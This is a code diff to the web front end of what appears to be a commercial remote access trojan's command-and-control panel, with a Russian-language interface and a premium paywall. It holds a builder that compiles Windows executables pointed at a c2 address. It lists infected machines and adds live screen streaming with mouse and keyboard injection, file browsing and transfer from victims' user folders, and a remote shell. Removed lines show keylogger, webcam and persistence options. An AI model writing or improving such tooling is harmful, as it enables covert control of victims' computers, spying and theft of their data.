@@ -13,6 +13,8 @@ td a{color:#e8e8e8;text-decoration:none}
 .fm-path{display:flex;gap:8px;margin-bottom:10px}
 .fm-path input{flex:1}
 .shot{max-width:100%;border:1px solid #1e1e1e;border-radius:8px;display:block}
+#stage:fullscreen{background:#000;display:flex;align-items:center;justify-content:center}
+#stage:fullscreen .shot{max-height:100vh;border:0;border-radius:0}
 `;
 
 const head = (title) => `<!doctype html><html lang="ru"><head><meta charset="utf-8">
@@ -58,6 +60,8 @@ function paywall() {
 }
 
 function appPage(user, clients) {
+  const online = clients.filter((c) => c.status === 'on').length;
+
   const rows = clients.map((c) => `<tr class="row">
 <td><a href="/app/client/${encodeURIComponent(c.id)}">${esc(c.host)}</a></td>
 <td>${esc(c.os)}</td><td>${esc(c.ip)}</td><td>${esc(c.tag || '—')}</td>
@@ -67,24 +71,32 @@ function appPage(user, clients) {
   const body = clients.length
     ? `<table><thead><tr><th>host</th><th>os</th><th>ip</th><th>тег</th><th>статус</th><th></th></tr></thead><tbody>${rows}</tbody></table>`
     : `<div class="empty"><div class="empty-i">0</div><h3>клиентов нет</h3>
-<p>Собери билд в разделе builder и запусти на машине — она появится здесь.</p>
+<p>Собери exe в разделе builder и запусти на машине — она появится здесь.</p>
 <a class="btn" href="/app/builder">открыть builder</a></div>`;
 
   return head('клиенты') + `<body><div class="app">${sidebar(user, 'clients')}<main>
 <header class="top"><input class="search" placeholder="поиск по host / ip / тегу">
-<span class="pill"><i class="dot ${clients.some((c) => c.status === 'on') ? 'on' : ''}"></i>${clients.filter((c) => c.status === 'on').length} online</span></header>
+<span class="pill"><i class="dot ${online ? 'on' : ''}"></i>${online} online</span></header>
 <div class="content">
 <div class="bar"><h2>userlist / ${clients.length}</h2><button class="btn" onclick="location.reload()">обновить</button></div>
 ${body}</div></main></div>${user.premium ? '' : paywall()}
 <script>
-async function kill(id){ if(!confirm('отключить клиента?')) return; await fetch('/api/clients/'+id+'/kill',{method:'POST'}); location.reload(); }
+async function kill(id) {
+  if (!confirm('отключить клиента?')) return;
+  await fetch('/api/clients/' + encodeURIComponent(id) + '/kill', { method: 'POST' });
+  location.reload();
+}
+setInterval(async () => {
+  const r = await fetch('/api/clients').catch(() => null);
+  if (r && r.ok) location.reload();
+}, 15000);
 </script></body></html>`;
 }
 
 function builderPage(user, host) {
   const c2 = `https://${host}`;
   return head('builder') + `<body><div class="app">${sidebar(user, 'builder')}<main>
-<header class="top"><span class="pill">сборка клиента</span></header>
+<header class="top"><span class="pill">сборка .exe</span></header>
 <div class="content">
 <div class="bar"><h2>builder</h2><button class="btn pri" id="go">собрать</button></div>
 <div class="builder">
@@ -93,35 +105,38 @@ function builderPage(user, host) {
     <label class="fld"><span>имя сборки</span><input id="name" type="text" value="build_001"></label>
     <label class="fld"><span>тег / группа</span><input id="tag" type="text" value="default"></label>
     <label class="fld"><span>c2 адрес</span><input id="c2" type="text" value="${esc(c2)}"></label>
-    <h3 style="margin-top:14px">функции</h3>
-    <div class="opts">
-      <label class="opt"><input class="chk" type="checkbox" data-f="autostart" checked>автозапуск</label>
-      <label class="opt"><input class="chk" type="checkbox" data-f="persistence" checked>persistence</label>
-      <label class="opt"><input class="chk" type="checkbox" data-f="screenshot" checked>скриншоты</label>
-      <label class="opt"><input class="chk" type="checkbox" data-f="keylogger">кейлоггер</label>
-      <label class="opt"><input class="chk" type="checkbox" data-f="proxy">прокси</label>
-      <label class="opt"><input class="chk" type="checkbox" data-f="webcam">вебкамера</label>
-    </div>
+    <div class="out" style="margin-top:12px">go · windows/amd64 · один файл, зависимостей нет</div>
   </div>
   <div class="card">
     <h3>результат</h3>
     <div class="out" id="out">статус: <b>ожидание</b><br>файл: —<br>размер: —</div>
-    <a class="btn pri wide" id="dl" style="margin-top:10px;display:none">скачать</a>
+    <a class="btn pri wide" id="dl" style="margin-top:10px;display:none">скачать exe</a>
   </div>
 </div></div></main></div>${user.premium ? '' : paywall()}
 <script>
 const out = document.getElementById('out');
+const clean = (s) => String(s).replace(/[&<>"]/g, (c) => ({ '&': '&amp;', '<': '&lt;', '>': '&gt;', '"': '&quot;' }[c]));
+
 document.getElementById('go').onclick = async () => {
-  const features = [...document.querySelectorAll('.chk')].filter((c) => c.checked).map((c) => c.dataset.f);
-  out.innerHTML = 'статус: <b>сборка…</b>';
-  const r = await fetch('/api/build', { method: 'POST', headers: { 'content-type': 'application/json' },
-    body: JSON.stringify({ name: document.getElementById('name').value, tag: document.getElementById('tag').value,
-      c2: document.getElementById('c2').value, features }) });
-  const j = await r.json();
-  if (!r.ok) { out.innerHTML = 'статус: <b>ошибка</b><br>' + (j.error || r.status); return; }
-  out.innerHTML = 'статус: <b>готово</b><br>файл: ' + j.file + '<br>размер: ' + (j.size / 1024).toFixed(1) + ' kb';
+  out.innerHTML = 'статус: <b>компиляция…</b><br>это занимает до минуты';
+  const r = await fetch('/api/build', {
+    method: 'POST',
+    headers: { 'content-type': 'application/json' },
+    body: JSON.stringify({
+      name: document.getElementById('name').value,
+      tag: document.getElementById('tag').value,
+      c2: document.getElementById('c2').value
+    })
+  });
+  const j = await r.json().catch(() => ({}));
+  if (!r.ok) {
+    out.innerHTML = 'статус: <b>ошибка</b><br>' + clean(j.error || r.status);
+    return;
+  }
+  out.innerHTML = 'статус: <b>готово</b><br>файл: ' + clean(j.file) + '<br>размер: ' + (j.size / 1048576).toFixed(2) + ' мб';
   const dl = document.getElementById('dl');
-  dl.href = j.url; dl.style.display = 'block';
+  dl.href = j.url;
+  dl.style.display = 'block';
 };
 </script></body></html>`;
 }
@@ -154,14 +169,20 @@ function settingsPage(user, error, ok) {
 
 function clientPage(user, c, tab) {
   const tabs = `<div class="tabs">
-<a class="tab${tab === 'rd' ? ' active' : ''}" href="/app/client/${encodeURIComponent(c.id)}">remote desktop</a>
-<a class="tab${tab === 'fm' ? ' active' : ''}" href="/app/client/${encodeURIComponent(c.id)}?tab=fm">file manager</a>
+<a class="tab${tab === 'rd' ? ' active' : ''}" href="/app/client/${encodeURIComponent(c.id)}">экран</a>
+<a class="tab${tab === 'fm' ? ' active' : ''}" href="/app/client/${encodeURIComponent(c.id)}?tab=fm">файлы</a>
 <a class="tab${tab === 'sh' ? ' active' : ''}" href="/app/client/${encodeURIComponent(c.id)}?tab=sh">shell</a></div>`;
 
-  const rd = `<div class="rd-bar"><button class="btn" id="snap">снимок</button><span class="pill">jpeg-снимок экрана</span></div>
-<div class="rd"><img class="shot" id="shot" alt="" style="display:none"><div class="rd-ph" id="ph">нажми «снимок»<br><span>${esc(c.os)} · ${esc(c.ip)}</span></div></div>`;
+  const rd = `<div class="rd-bar">
+<button class="btn pri" id="play">старт</button>
+<select id="q"><option value="2">эконом</option><option value="1">нативно</option></select>
+<span class="pill" id="fps">0 fps</span>
+<button class="btn" id="full">полный экран</button></div>
+<div class="rd" id="stage"><img class="shot" id="scr" alt="" style="display:none;cursor:crosshair">
+<div class="rd-ph" id="ph">нажми «старт»<br><span>${esc(c.os)} · ${esc(c.ip)}</span></div></div>
+<input id="keys" class="search" style="width:100%;margin-top:10px" placeholder="клик по экрану — мышь, правый клик — правый клик, фокус в это поле — клавиатура">`;
 
-  const fm = `<div class="fm-path"><input id="path" value="." placeholder="C:\\Users"><button class="btn" id="up">вверх</button><button class="btn" id="go">перейти</button></div>
+  const fm = `<div class="fm-path"><input id="path" value="C:\\Users" placeholder="C:\\"><button class="btn" id="up">вверх</button><button class="btn" id="go">перейти</button></div>
 <div class="fm-path"><input id="file" type="file" multiple><button class="btn pri" id="send">загрузить</button></div>
 <div id="list" class="out">загрузка…</div>`;
 
@@ -171,59 +192,146 @@ function clientPage(user, c, tab) {
   return head(c.host) + `<body><div class="app">${sidebar(user, 'clients')}<main>
 <header class="top"><a class="btn" href="/app">назад</a>
 <span class="pill"><i class="dot ${c.status === 'on' ? 'on' : ''}"></i>${esc(c.host)}</span>
-<span class="pill">${esc(c.user)}</span><span class="pill">${esc(c.ip)}</span></header>
+<span class="pill">${esc(c.user)}</span><span class="pill">${esc(c.ip)}</span><span class="pill">${esc(c.tag || '—')}</span></header>
 <div class="content">${tabs}${tab === 'fm' ? fm : tab === 'sh' ? sh : rd}</div></main></div>${user.premium ? '' : paywall()}
 <script>
 const ID = ${JSON.stringify(c.id)};
 const online = ${c.status === 'on'};
+const api = (p) => '/api/clients/' + encodeURIComponent(ID) + p;
+
 async function cmd(type, arg, data) {
   if (!online) return { ok: false, data: 'клиент офлайн' };
-  const r = await fetch('/api/clients/' + encodeURIComponent(ID) + '/cmd', { method: 'POST',
-    headers: { 'content-type': 'application/json' }, body: JSON.stringify({ type, arg, data }) });
-  return r.json();
+  const r = await fetch(api('/cmd'), {
+    method: 'POST',
+    headers: { 'content-type': 'application/json' },
+    body: JSON.stringify({ type, arg, data })
+  });
+  return r.json().catch(() => ({ ok: false, data: 'ошибка сети' }));
+}
+
+async function input(ev) {
+  if (!online) return;
+  await fetch(api('/input'), {
+    method: 'POST',
+    headers: { 'content-type': 'application/json' },
+    body: JSON.stringify(ev)
+  }).catch(() => {});
 }
 ${tab === 'rd' ? `
-document.getElementById('snap').onclick = async () => {
-  const j = await cmd('shot');
-  if (!j.ok || !j.data) { document.getElementById('ph').textContent = j.data || 'снимок не получен'; return; }
-  const img = document.getElementById('shot');
-  img.src = 'data:image/png;base64,' + j.data;
-  img.style.display = 'block';
-  document.getElementById('ph').style.display = 'none';
-};` : ''}
-${tab === 'sh' ? `
-const out = document.getElementById('out');
-const input = document.getElementById('cmd');
-async function run() {
-  const c = input.value.trim();
-  if (!c) return;
-  out.textContent += '\\n> ' + c + '\\n';
-  input.value = '';
-  const j = await cmd('shell', c);
-  out.textContent += (j.data || '') + '\\n';
-  out.scrollTop = out.scrollHeight;
+const scr = document.getElementById('scr');
+const ph = document.getElementById('ph');
+const fpsEl = document.getElementById('fps');
+const playBtn = document.getElementById('play');
+const keys = document.getElementById('keys');
+let live = false, frames = 0, t0 = 0, obj = null;
+
+async function loop() {
+  if (!live) return;
+  try {
+    const r = await fetch(api('/frame') + '?t=' + Date.now(), { cache: 'no-store' });
+    if (r.status === 200) {
+      const blob = await r.blob();
+      if (obj) URL.revokeObjectURL(obj);
+      obj = URL.createObjectURL(blob);
+      scr.src = obj;
+      scr.style.display = 'block';
+      ph.style.display = 'none';
+      frames++;
+    }
+  } catch {}
+  setTimeout(loop, 120);
 }
+
+setInterval(() => {
+  const now = performance.now();
+  if (t0) fpsEl.textContent = Math.round(frames * 1000 / (now - t0)) + ' fps';
+  frames = 0;
+  t0 = now;
+}, 1000);
+
+playBtn.onclick = async () => {
+  live = !live;
+  playBtn.textContent = live ? 'стоп' : 'старт';
+  playBtn.classList.toggle('pri', !live);
+  await fetch(api('/stream'), {
+    method: 'POST',
+    headers: { 'content-type': 'application/json' },
+    body: JSON.stringify({ on: live, scale: Number(document.getElementById('q').value) })
+  }).catch(() => {});
+  if (live) { frames = 0; t0 = performance.now(); loop(); }
+  else fpsEl.textContent = '0 fps';
+};
+
+scr.onclick = (e) => {
+  const r = scr.getBoundingClientRect();
+  input({ type: 'click', x: (e.clientX - r.left) / r.width, y: (e.clientY - r.top) / r.height });
+  keys.focus();
+};
+
+scr.oncontextmenu = (e) => {
+  e.preventDefault();
+  const r = scr.getBoundingClientRect();
+  input({ type: 'rclick', x: (e.clientX - r.left) / r.width, y: (e.clientY - r.top) / r.height });
+};
+
+scr.onmousemove = (e) => {
+  const r = scr.getBoundingClientRect();
+  input({ type: 'move', x: (e.clientX - r.left) / r.width, y: (e.clientY - r.top) / r.height });
+};
+
+keys.onkeydown = (e) => {
+  e.preventDefault();
+  if (e.key.length === 1) input({ type: 'text', text: e.key });
+  else input({ type: 'key', key: e.key });
+};
+
+document.getElementById('full').onclick = () => {
+  if (document.fullscreenElement) document.exitFullscreen();
+  else document.getElementById('stage').requestFullscreen();
+};
+
+window.addEventListener('beforeunload', () => {
+  if (live) navigator.sendBeacon(api('/stream'), new Blob([JSON.stringify({ on: false })], { type: 'application/json' }));
+});` : ''}
+${tab === 'sh' ? `
+const shOut = document.getElementById('out');
+const shInput = document.getElementById('cmd');
+
+async function run() {
+  const c = shInput.value.trim();
+  if (!c) return;
+  shOut.textContent += '\\n> ' + c + '\\n';
+  shInput.value = '';
+  const j = await cmd('shell', c);
+  shOut.textContent += (j.data || '') + '\\n';
+  shOut.scrollTop = shOut.scrollHeight;
+}
+
 document.getElementById('run').onclick = run;
-input.addEventListener('keydown', (e) => { if (e.key === 'Enter') run(); });` : ''}
+shInput.addEventListener('keydown', (e) => { if (e.key === 'Enter') run(); });` : ''}
 ${tab === 'fm' ? `
 const pathIn = document.getElementById('path');
 const list = document.getElementById('list');
+
 function join(base, name) {
-  if (name === '..') return base.replace(/[\\\\/][^\\\\/]+$/, '') || '.';
+  if (name === '..') return base.replace(/[\\\\/][^\\\\/]+$/, '') || 'C:\\\\';
   return base.replace(/[\\\\/]+$/, '') + '/' + name;
 }
+
 async function load(p) {
   pathIn.value = p;
   list.textContent = 'загрузка…';
-  const r = await fetch('/api/clients/' + encodeURIComponent(ID) + '/files?path=' + encodeURIComponent(p));
-  const j = await r.json();
+  const r = await fetch(api('/files?path=' + encodeURIComponent(p)));
+  const j = await r.json().catch(() => ({ ok: false, error: 'ошибка сети' }));
   if (!j.ok) { list.textContent = j.error || 'не удалось прочитать'; return; }
   list.innerHTML = '';
-  const parent = document.createElement('div');
-  parent.className = 'crumb';
-  parent.innerHTML = '<a href="#">..</a>';
-  parent.onclick = (e) => { e.preventDefault(); load(join(p, '..')); };
-  list.appendChild(parent);
+
+  const up = document.createElement('div');
+  up.className = 'crumb';
+  up.innerHTML = '<a href="#">..</a>';
+  up.onclick = (e) => { e.preventDefault(); load(join(p, '..')); };
+  list.appendChild(up);
+
   for (const it of j.items) {
     const row = document.createElement('div');
     row.style.cssText = 'display:flex;gap:10px;align-items:center;padding:3px 0';
@@ -233,7 +341,7 @@ async function load(p) {
     a.onclick = (e) => {
       e.preventDefault();
       if (it.dir) load(join(p, it.name));
-      else location.href = '/api/clients/' + encodeURIComponent(ID) + '/file?path=' + encodeURIComponent(join(p, it.name));
+      else location.href = api('/file?path=' + encodeURIComponent(join(p, it.name)));
     };
     const size = document.createElement('span');
     size.style.cssText = 'color:#666;font-size:11px';
@@ -242,16 +350,17 @@ async function load(p) {
     list.appendChild(row);
   }
 }
+
 document.getElementById('go').onclick = () => load(pathIn.value);
 document.getElementById('up').onclick = () => load(join(pathIn.value, '..'));
+
 document.getElementById('send').onclick = async () => {
-  const files = document.getElementById('file').files;
-  for (const f of files) {
-    await fetch('/api/clients/' + encodeURIComponent(ID) + '/file?path=' + encodeURIComponent(join(pathIn.value, f.name)),
-      { method: 'POST', body: f });
+  for (const f of document.getElementById('file').files) {
+    await fetch(api('/file?path=' + encodeURIComponent(join(pathIn.value, f.name))), { method: 'POST', body: f });
   }
   load(pathIn.value);
 };
+
 load(pathIn.value);` : ''}
 </script></body></html>`;
 }
